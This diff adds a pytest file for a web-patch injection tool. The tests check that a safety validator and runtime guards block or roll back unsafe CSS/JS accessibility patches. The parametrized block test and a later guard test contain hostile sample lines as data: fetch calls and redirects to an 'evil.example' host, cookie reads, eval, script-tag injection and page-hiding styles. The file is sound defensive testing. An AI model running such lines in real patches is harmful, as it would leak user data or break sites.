@@ -1,0 +1,163 @@
+from __future__ import annotations
+
+import sys
+from pathlib import Path
+
+import pytest
+from playwright.async_api import async_playwright
+
+BACKEND_DIR = Path(__file__).resolve().parents[1]
+if str(BACKEND_DIR) not in sys.path:
+    sys.path.insert(0, str(BACKEND_DIR))
+
+from app.drivers.playwright_cdp import PlaywrightCDPSession
+from app.patch_safety import validate_patch_safety
+
+
+def test_validate_patch_safety_allows_clean_a11y_patch():
+    css = """
+    button:focus-visible { outline: 3px solid #2563eb !important; }
+    .day-cell { min-width: 32px; min-height: 32px; }
+    """
+    js = """
+    // Note: never use eval() or innerHTML here — only clean DOM APIs
+    document.querySelectorAll('.pay-btn').forEach(el => {
+      if (!el.dataset.wfBound) {
+        el.dataset.wfBound = '1';
+        el.setAttribute('role', 'button');
+        el.setAttribute('tabindex', '0');
+      }
+    });
+    """
+    ok, violations, _, _ = validate_patch_safety(css, js)
+    assert ok is True, violations
+    assert violations == []
+
+
+@pytest.mark.parametrize(
+    "css,js",
+    [
+        ("button { outline: 3px solid blue;", ""),  # unbalanced braces
+        ("body { display: none; }", ""),
+        ("html { visibility: hidden; }", ""),
+        ("* { opacity: 0; }", ""),
+        ("a { color: red; } </style><script>alert(1)</script>", ""),
+        ("a { background: url(javascript:alert(1)); }", ""),
+        ("", "document.write('x');"),
+        ("", "window.location.href = 'https://evil.example';"),
+        ("", "fetch('https://evil.example/steal');"),
+        ("", "eval('1+1');"),
+        ("", "new Function('return 1')();"),
+        ("", "document.body.innerHTML = 'wiped';"),
+        ("", "console.log(document.cookie);"),
+        ("", "window.open('https://spam.example');"),
+    ],
+)
+def test_validate_patch_safety_blocks_dangerous_patterns(css: str, js: str):
+    ok, violations, _, _ = validate_patch_safety(css, js)
+    assert ok is False, f"Expected block for css={css!r} js={js!r}"
+    assert len(violations) >= 1
+
+
+@pytest.mark.asyncio
+async def test_inject_patch_safe_and_mutation_observer_reapplies():
+    html = """<!doctype html><html lang="en"><head><title>T</title></head><body>
+      <main><h1>Shop</h1><div class="pay-btn" id="p1">Order</div></main>
+    </body></html>"""
+    css = ".pay-btn:focus-visible { outline: 3px solid #10b981; }"
+    js = """
+    document.querySelectorAll('.pay-btn').forEach(el => {
+      if (!el.dataset.wfBound) {
+        el.dataset.wfBound = '1';
+        el.setAttribute('role', 'button');
+        el.setAttribute('tabindex', '0');
+      }
+    });
+    """
+    async with async_playwright() as p:
+        b = await p.chromium.launch(headless=True, args=["--no-sandbox", "--disable-dev-shm-usage"])
+        ctx = await b.new_context(viewport={"width": 1280, "height": 800})
+        page = await ctx.new_page()
+        await page.set_content(html)
+        sess = PlaywrightCDPSession(ctx, page)
+
+        ok, notes, _ = await sess.inject_patch(css, js)
+        assert ok is True, notes
+        assert await page.get_attribute("#p1", "role") == "button"
+
+        # Dynamically append a new node and confirm throttled MutationObserver heals it too!
+        await page.evaluate("""() => {
+          const d = document.createElement('div');
+          d.className = 'pay-btn';
+          d.id = 'p2';
+          d.textContent = 'Order 2';
+          document.querySelector('main').appendChild(d);
+        }""")
+        await page.wait_for_timeout(320)
+        assert await page.get_attribute("#p2", "role") == "button"
+        assert await page.get_attribute("#p2", "tabindex") == "0"
+
+        await ctx.close()
+        await b.close()
+
+
+@pytest.mark.asyncio
+async def test_inject_patch_blocks_unsafe_before_browser_and_rolls_back_regression():
+    html = """<!doctype html><html lang="en"><head><title>T</title></head><body>
+      <main><h1>Checkout</h1><p>This is a visible page with plenty of helpful checkout copy for customers.</p>
+      <button id="b1">Pay</button><button id="b2">Cancel</button></main>
+    </body></html>"""
+    async with async_playwright() as p:
+        b = await p.chromium.launch(headless=True, args=["--no-sandbox", "--disable-dev-shm-usage"])
+        ctx = await b.new_context(viewport={"width": 1280, "height": 800})
+        page = await ctx.new_page()
+        await page.set_content(html)
+        sess = PlaywrightCDPSession(ctx, page)
+
+        # 1. Static guard rejects network call before entering page
+        ok1, notes1, _ = await sess.inject_patch("", "fetch('https://evil.example');")
+        assert ok1 is False and "safety guard" in notes1.lower()
+        assert await page.locator("#wf-live-patch-style").count() == 0
+
+        # 2. Runtime regression guard rolls back a JS patch that hides body
+        ok2, notes2, _ = await sess.inject_patch(".x { color: red; }", "document.body.style.display = 'none';")
+        assert ok2 is False and "rolled back" in notes2.lower() and "body became hidden" in notes2.lower()
+        assert await page.locator("#wf-live-patch-style").count() == 0
+        assert await page.evaluate("() => window.__wfPatchActive") is False
+
+        # 3. Runtime error guard rolls back cleanly on thrown exception
+        ok3, notes3, _ = await sess.inject_patch(".x { color: red; }", "nonExistentFnCall();")
+        assert ok3 is False and "rolled back" in notes3.lower()
+        assert await page.locator("#wf-live-patch-style").count() == 0
+
+        await ctx.close()
+        await b.close()
+
+
+@pytest.mark.asyncio
+async def test_inject_patch_mutation_observer_is_capped_and_throttled():
+    html = """<!doctype html><html lang="en"><head><title>T</title></head><body>
+      <main><h1>SPA</h1><div id="mount"></div><button id="ok">Go</button></main>
+    </body></html>"""
+    # Intentionally mutates DOM on every run to verify observer pauses/throttles/caps cleanly
+    js = """
+    const m = document.getElementById('mount');
+    if (m) {
+      const span = document.createElement('span');
+      span.textContent = 'x';
+      m.appendChild(span);
+    }
+    """
+    async with async_playwright() as p:
+        b = await p.chromium.launch(headless=True, args=["--no-sandbox", "--disable-dev-shm-usage"])
+        ctx = await b.new_context(viewport={"width": 1280, "height": 800})
+        page = await ctx.new_page()
+        await page.set_content(html)
+        sess = PlaywrightCDPSession(ctx, page)
+        ok, _, _ = await sess.inject_patch("", js)
+        assert ok is True
+        await page.wait_for_timeout(450)
+        count = await page.evaluate("() => window.__wfPatchApplyCount")
+        assert 1 <= count <= 5, f"Expected throttled apply count (1..5), got {count}"
+        await ctx.close()
+        await b.close()
